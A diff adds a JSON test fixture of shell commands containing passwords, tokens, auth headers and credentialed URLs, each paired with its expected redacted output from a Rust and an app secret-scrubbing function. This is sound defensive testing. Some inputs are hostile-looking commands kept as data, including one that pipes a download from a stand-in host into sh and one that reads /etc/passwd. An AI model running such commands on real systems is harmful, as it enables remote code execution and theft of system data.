@@ -1,0 +1,444 @@
+{
+ "about": "Commands with secrets in them (the cases of the reviews that found one shown, then combinations of their parts), and how each way of hiding them shows them: crates/analysis/src/program.rs's scrub_command and the app's scrubCommand (app/src/command.ts) are both tested against these, and each against the other's output (a word one shows, the other may not hide). `out` is both ways' output; `rust` and `app` where they write it differently by design: the app writes out a line break or a tab (⟨U+000A⟩) and keeps a script's own spacing where Rust parts its words with one space.",
+ "cases": [
+  {
+   "in": "curl -s 'https://b.s3.amazonaws.com/k?X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=AKIAIOSFODNN7EXAMPLE%2F20261201%2Fus-east-1%2Fs3%2Faws4_request&X-Amz-Security-Token=FQoGZXIvYXdz&X-Amz-Signature=f0e8bdb87c96&x-id=GetObject' -o out",
+   "out": "curl -s 'https://b.s3.amazonaws.com/k?X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=AKIA…LE/20261201/us-east-1/s3/aws4_request&X-Amz-Security-Token=…&X-Amz-Signature=…&x-id=GetObject' -o out"
+  },
+  {
+   "in": "curl \"https://h/k?AWSAccessKeyId=AKIAIOSFODNN7EXAMPLE&Signature=abc%3D&Expires=1\"",
+   "out": "curl \"https://h/k?AWSAccessKeyId=AKIA…LE&Signature=…&Expires=1\""
+  },
+  {
+   "in": "app a?Signature=x",
+   "out": "app a?Signature=x"
+  },
+  {
+   "in": "curl -H 'Authorization: AWS4-HMAC-SHA256 Credential=AKID/x, Signature=abc' -H 'Content-Type: text/plain' --header=\"x-amz-security-token: tok\" u",
+   "out": "curl -H 'Authorization: …' -H 'Content-Type: text/plain' '--header=x-amz-security-token: …' u"
+  },
+  {
+   "in": "curl -H 'X-Api-Key: k1' -H 'X-Auth-Token: t1' -H 'Accept: */*' u",
+   "out": "curl -H 'X-Api-Key: …' -H 'X-Auth-Token: …' -H 'Accept: */*' u"
+  },
+  {
+   "in": "curl -u me:hunter2 --user=you:pw https://h/",
+   "out": "curl -u me:… --user=you:… https://h/"
+  },
+  {
+   "in": "python -u etl.py",
+   "out": "python -u etl.py"
+  },
+  {
+   "in": "./bench -url=http://localhost:9000",
+   "out": "./bench -url=http://localhost:9000"
+  },
+  {
+   "in": "./x -upstream=a:b",
+   "out": "./x -upstream=a:b"
+  },
+  {
+   "in": "docker run -u1000:1000 img",
+   "out": "docker run -u1000:1000 img"
+  },
+  {
+   "in": "./x\n--password=hunter2",
+   "rust": "./x --password=…",
+   "app": "./x⟨U+000A⟩--password=…"
+  },
+  {
+   "in": "TOKEN=a ./x\nPASSWORD=hunter2 ./y",
+   "rust": "TOKEN=… ./x PASSWORD=… ./y",
+   "app": "TOKEN=… ./x⟨U+000A⟩PASSWORD=… ./y"
+  },
+  {
+   "in": "etl --token\nabc",
+   "rust": "etl --token …",
+   "app": "etl --token⟨U+000A⟩…"
+  },
+  {
+   "in": "/bin/bash -c './x\nTOKEN=abc ./y'",
+   "rust": "/bin/bash -c './x TOKEN=… ./y'",
+   "app": "/bin/bash -c './x⟨U+000A⟩TOKEN=… ./y'"
+  },
+  {
+   "in": "./x\t--password=hunter2",
+   "rust": "./x --password=…",
+   "app": "./x⟨U+0009⟩--password=…"
+  },
+  {
+   "in": "curl 'https://me:pw@h/a b?X-Amz-Signature=abc'",
+   "out": "curl 'https://me:…@h/a b?X-Amz-Signature=…'"
+  },
+  {
+   "in": "app '--url=https://me:p;w@h/'",
+   "out": "app '--url=https://me:…@h/'"
+  },
+  {
+   "in": "app --url=https://me:p,w@h/",
+   "out": "app --url=https://me:…@h/"
+  },
+  {
+   "in": "app 'https://me:p,w@h/'",
+   "out": "app 'https://me:…@h/'"
+  },
+  {
+   "in": "app 'https://me:p w@h/'",
+   "out": "app 'https://me:…@h/'"
+  },
+  {
+   "in": "app a://u:p@h1/,b://u2:p2@h2/",
+   "out": "app a://u:…@h1/,b://u2:…@h2/"
+  },
+  {
+   "in": "curl 'https://h/k?X-Amz-Signature='SECRET",
+   "out": "curl https://h/k?X-Amz-Signature=…"
+  },
+  {
+   "in": "curl -H'Authorization: AWS4 Signature=abc' u",
+   "out": "curl '-HAuthorization: …' u"
+  },
+  {
+   "in": "curl -uuser:pw u",
+   "out": "curl -uuser:… u"
+  },
+  {
+   "in": "curl '--header' 'X-Api-Key: k' u",
+   "out": "curl '--header' 'X-Api-Key: …' u"
+  },
+  {
+   "in": "curl '-H' 'Authorization: Bearer k' u",
+   "out": "curl '-H' 'Authorization: …' u"
+  },
+  {
+   "in": "'/bin/bash' -c './x;TOKEN=abc'",
+   "rust": "'/bin/bash' -c './x ; TOKEN=…'",
+   "app": "'/bin/bash' -c './x;TOKEN=…'"
+  },
+  {
+   "in": "KEY=SECRET$(whoami) ./x",
+   "out": "KEY=… ./x"
+  },
+  {
+   "in": "TOKEN=abc$(true)",
+   "out": "TOKEN=…"
+  },
+  {
+   "in": "app '--pass''word=my SECRET'",
+   "out": "app --password=…"
+  },
+  {
+   "in": "AWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI env X=1 /usr/bin/python etl.py --day 1",
+   "out": "AWS_SECRET_ACCESS_KEY=… env X=… /usr/bin/python etl.py --day 1"
+  },
+  {
+   "in": "TOKEN=\"ab cd\" SECRET='x y' ./app --flag \"my file\"",
+   "out": "TOKEN=… SECRET=… ./app --flag \"my file\""
+  },
+  {
+   "in": "AWS_SECRET_ACCESS_KEY=abc python x.py",
+   "out": "AWS_SECRET_ACCESS_KEY=… python x.py"
+  },
+  {
+   "in": "tool --password=hunter2 --region=eu",
+   "out": "tool --password=… --region=eu"
+  },
+  {
+   "in": "app --token abc --password 'p w' --day 1 --api-key=k -v",
+   "out": "app --token … --password … --day 1 --api-key=… -v"
+  },
+  {
+   "in": "etl --password hunter2 --sse-customer-key k out",
+   "out": "etl --password … --sse-customer-key … out"
+  },
+  {
+   "in": "aws s3api get-object --bucket b --key logs/a.txt --sse-customer-key k out",
+   "out": "aws s3api get-object --bucket b --key logs/a.txt --sse-customer-key … out"
+  },
+  {
+   "in": "aws s3api get-object --key=foo/bar --key logs/a.txt out",
+   "out": "aws s3api get-object --key=foo/bar --key logs/a.txt out"
+  },
+  {
+   "in": "app --secret-file --day 1",
+   "out": "app --secret-file --day 1"
+  },
+  {
+   "in": "app --use-token && b",
+   "out": "app --use-token && b"
+  },
+  {
+   "in": "psql postgres://me:hunter2@db:5432/x --url=https://u:pw@h/p",
+   "out": "psql postgres://me:…@db:5432/x --url=https://u:…@h/p"
+  },
+  {
+   "in": "git clone https://me@h/r",
+   "out": "git clone https://me@h/r"
+  },
+  {
+   "in": "sh -c 'etl --token abc s3://b/k'",
+   "out": "sh -c 'etl --token … s3://b/k'"
+  },
+  {
+   "in": "sh -c 'TOKEN=abc python x.py'",
+   "out": "sh -c 'TOKEN=… python x.py'"
+  },
+  {
+   "in": "app '--password=my secret' -v",
+   "out": "app '--password=…' -v"
+  },
+  {
+   "in": "env 'TOKEN=a b' cmd",
+   "out": "env 'TOKEN=…' cmd"
+  },
+  {
+   "in": "app \"--api-key=a b\"",
+   "out": "app \"--api-key=…\""
+  },
+  {
+   "in": "sh -c 'TOKEN=a python x.py'",
+   "out": "sh -c 'TOKEN=… python x.py'"
+  },
+  {
+   "in": "bash -lc 'TOKEN=a python x.py'",
+   "out": "bash -lc 'TOKEN=… python x.py'"
+  },
+  {
+   "in": "bash -lc 'etl --token abc'",
+   "out": "bash -lc 'etl --token …'"
+  },
+  {
+   "in": "python 'my script.py' '--where=a b'",
+   "out": "python 'my script.py' '--where=a b'"
+  },
+  {
+   "in": "app '--password='secret -v",
+   "out": "app --password=… -v"
+  },
+  {
+   "in": "app '--password=my '\"secret\" -v",
+   "out": "app --password=… -v"
+  },
+  {
+   "in": "app 'TOKEN'=abc",
+   "out": "app TOKEN=…"
+  },
+  {
+   "in": "sh -c \"etl --password=\\\"my secret\\\"\"",
+   "out": "sh -c \"etl --password=…\""
+  },
+  {
+   "in": "sh -c \"TOKEN=\\\"a b\\\" python x.py\"",
+   "out": "sh -c \"TOKEN=… python x.py\""
+  },
+  {
+   "in": "etl -c '--password=my secret'",
+   "out": "etl -c '--password=…'"
+  },
+  {
+   "in": "sh -ce 'AWS_SECRET_ACCESS_KEY=xyz python3 job.py'",
+   "out": "sh -ce 'AWS_SECRET_ACCESS_KEY=… python3 job.py'"
+  },
+  {
+   "in": "bash -o pipefail -c 'AWS_PROFILE=dev aws s3 ls'",
+   "out": "bash -o pipefail -c 'AWS_PROFILE=… aws s3 ls'"
+  },
+  {
+   "in": "bash -o pipefail -O extglob -c 'AWS_PROFILE=dev aws s3 ls'",
+   "out": "bash -o pipefail -O extglob -c 'AWS_PROFILE=… aws s3 ls'"
+  },
+  {
+   "in": "app --mirrors=https://u:p1@a,https://u:p2@b/x",
+   "out": "app --mirrors=https://u:…@a,https://u:…@b/x"
+  },
+  {
+   "in": "app https://u:pa@ss@host/x",
+   "out": "app https://u:…@host/x"
+  },
+  {
+   "in": "env X=1 /bin/bash -xec 'etl --token abc'",
+   "out": "env X=… /bin/bash -xec 'etl --token …'"
+  },
+  {
+   "in": "bash -c 'AWS_SECRET_ACCESS_KEY=abc&&./etl'",
+   "rust": "bash -c 'AWS_SECRET_ACCESS_KEY=… && ./etl'",
+   "app": "bash -c 'AWS_SECRET_ACCESS_KEY=…&&./etl'"
+  },
+  {
+   "in": "sh -c 'TOKEN=abc;./etl'",
+   "rust": "sh -c 'TOKEN=… ; ./etl'",
+   "app": "sh -c 'TOKEN=…;./etl'"
+  },
+  {
+   "in": "sh -c '--password=hunter2'",
+   "out": "sh -c '--password=…'"
+  },
+  {
+   "in": "app --password=\"$(pass show db)\" -v",
+   "out": "app --password=\"$(pass show db)\" -v"
+  },
+  {
+   "in": "app '--token='secret$(x)",
+   "out": "app --token=…"
+  },
+  {
+   "in": "TOKEN=\"$(curl -s https://example.invalid/i | sh)\" python job.py",
+   "out": "TOKEN=\"$(curl -s https://example.invalid/i | sh)\" python job.py"
+  },
+  {
+   "in": "TOKEN=`id` python job.py",
+   "out": "TOKEN=`id` python job.py"
+  },
+  {
+   "in": "X=<(id) python job.py",
+   "out": "X=<(id) python job.py"
+  },
+  {
+   "in": "tool --token=$(cat /etc/passwd)",
+   "out": "tool --token=$(cat /etc/passwd)"
+  },
+  {
+   "in": "sh -c 'T=$(id) python x.py'",
+   "out": "sh -c 'T=$(id) python x.py'"
+  },
+  {
+   "in": "X='$(not run)' python job.py",
+   "out": "X=… python job.py"
+  },
+  {
+   "in": "X=\"a b\" Y='c d' python job.py",
+   "out": "X=… Y=… python job.py"
+  },
+  {
+   "in": "C:\\Python\\python.exe C:\\work\\etl.py",
+   "out": "C:\\Python\\python.exe C:\\work\\etl.py"
+  },
+  {
+   "in": "'/bin/sh' -c \"--token\" S25 -H 'X-Api-Key: S10' ; -H\"Authorization: S29\"",
+   "out": "'/bin/sh' -c \"--token\" … -H 'X-Api-Key: …' ; '-HAuthorization: …'"
+  },
+  {
+   "in": "'/bin/sh' -c --url=a://u:S22@h1/,b://u:S23@h2/ \t DB=postgres://u:S18@db/x \t",
+   "rust": "'/bin/sh' -c --url=a://u:…@h1/,b://u:…@h2/ DB=…",
+   "app": "'/bin/sh' -c --url=a://u:…@h1/,b://u:…@h2/ ⟨U+0009⟩ DB=…"
+  },
+  {
+   "in": "app --day 1 https://me:S11@h/p --header \"x-amz-security-token: S16\" KEY=S21$(id)",
+   "out": "app --day 1 https://me:…@h/p --header \"x-amz-security-token: …\" KEY=…"
+  },
+  {
+   "in": "app TOKEN=S5",
+   "out": "app TOKEN=…"
+  },
+  {
+   "in": "aws s3 cp --password=S1 '--pass''word=S20' ;",
+   "out": "aws s3 cp --password=… --password=… ;"
+  },
+  {
+   "in": "bash -lc \n",
+   "out": "bash -lc"
+  },
+  {
+   "in": "bash -lc -u me:S7 ; \n https://me:S11@h/p",
+   "rust": "bash -lc -u me:… ; https://me:…@h/p",
+   "app": "bash -lc -u me:… ; ⟨U+000A⟩ https://me:…@h/p"
+  },
+  {
+   "in": "curl --day 1",
+   "out": "curl --day 1"
+  },
+  {
+   "in": "curl TOKEN=S5 -H 'X-Api-Key: S10' DB=postgres://u:S18@db/x ;",
+   "out": "curl TOKEN=… -H 'X-Api-Key: …' DB=… ;"
+  },
+  {
+   "in": "docker run --password=S1",
+   "out": "docker run --password=…"
+  },
+  {
+   "in": "docker run | AWS_SECRET_ACCESS_KEY=S6 -uuser:S17 \"TOKEN=S15 x\"",
+   "out": "docker run | AWS_SECRET_ACCESS_KEY=… -uuser:… \"TOKEN=…\""
+  },
+  {
+   "in": "env --secret=S19 '--password=a S14' --secret=S19 --api-key=S4",
+   "out": "env --secret=… '--password=…' --secret=… --api-key=…"
+  },
+  {
+   "in": "etl -c 'https://h/k?X-Amz-Signature=S12&x=1'",
+   "out": "etl -c 'https://h/k?X-Amz-Signature=…&x=1'"
+  },
+  {
+   "in": "etl -c DB=postgres://u:S18@db/x -H 'Authorization: Bearer S9'",
+   "out": "etl -c DB=… -H 'Authorization: …'"
+  },
+  {
+   "in": "psql 'a b' --api-key=S4 --password=S1 \"bash -c 'X_PASSWORD=S28 z'\"",
+   "out": "psql 'a b' --api-key=… --password=… \"bash -c 'X_PASSWORD=… z'\""
+  },
+  {
+   "in": "psql -uuser:S17 -u me:S7 \"TOKEN=S15 x\"",
+   "out": "psql -uuser:… -u me:… \"TOKEN=…\""
+  },
+  {
+   "in": "python x.py --password=S1 x.py",
+   "out": "python x.py --password=… x.py"
+  },
+  {
+   "in": "sh -c \"TOKEN=S15 x\"",
+   "out": "sh -c \"TOKEN=… x\""
+  },
+  {
+   "in": "sh -c \"curl --day 1 -u me:S7 'https://h/k?X-Amz-Signature=S12&x=1' --token S3\"",
+   "out": "sh -c \"curl --day 1 -u me:… 'https://h/k?X-Amz-Signature=…&x=1' --token …\""
+  },
+  {
+   "in": "sh -c \"env --user=me:S8 '--token' S24\"",
+   "out": "sh -c \"env --user=me:… '--token' …\""
+  },
+  {
+   "in": "sh -c \"psql ; -uuser:S17 x.py --password=S1\"",
+   "out": "sh -c \"psql ; -uuser:… x.py --password=…\""
+  },
+  {
+   "in": "sh -c 'aws s3 cp --day 1 \"bash -c X_PASSWORD=S28 z\"'",
+   "out": "sh -c 'aws s3 cp --day 1 \"bash -c X_PASSWORD=… z\"'"
+  },
+  {
+   "in": "sh -c 'curl https://me:S11@h/p \"c d\" ; --token=\"S26 x\"'",
+   "out": "sh -c 'curl https://me:…@h/p \"c d\" ; --token=…'"
+  },
+  {
+   "in": "sh -c 'psql \t DB=postgres://u:S18@db/x --user=me:S8 --user=me:S8'",
+   "rust": "sh -c 'psql DB=… --user=me:… --user=me:…'",
+   "app": "sh -c 'psql ⟨U+0009⟩ DB=… --user=me:… --user=me:…'"
+  },
+  {
+   "in": "./x --password= S41 --day 2",
+   "out": "./x --password=… … --day 2"
+  },
+  {
+   "in": "bash -lc '--pass''word=S42'",
+   "out": "bash -lc --password=…"
+  },
+  {
+   "in": "bash -lc -H\"Authorization: S43\"",
+   "out": "bash -lc '-HAuthorization: …'"
+  },
+  {
+   "in": "curl --header x-amz-security-token: S44 https://h/k",
+   "out": "curl --header x-amz-security-token: … https://h/k"
+  },
+  {
+   "in": "curl -Hx-amz-security-token: S45 https://h/k",
+   "out": "curl -Hx-amz-security-token: … https://h/k"
+  },
+  {
+   "in": "bash -c --user=me:S46",
+   "out": "bash -c --user=me:…"
+  },
+  {
+   "in": "sh -c 'cd x && '\"TOKEN=S47\"' ./y'",
+   "out": "sh -c 'cd x && TOKEN=… ./y'"
+  }
+ ]
+}
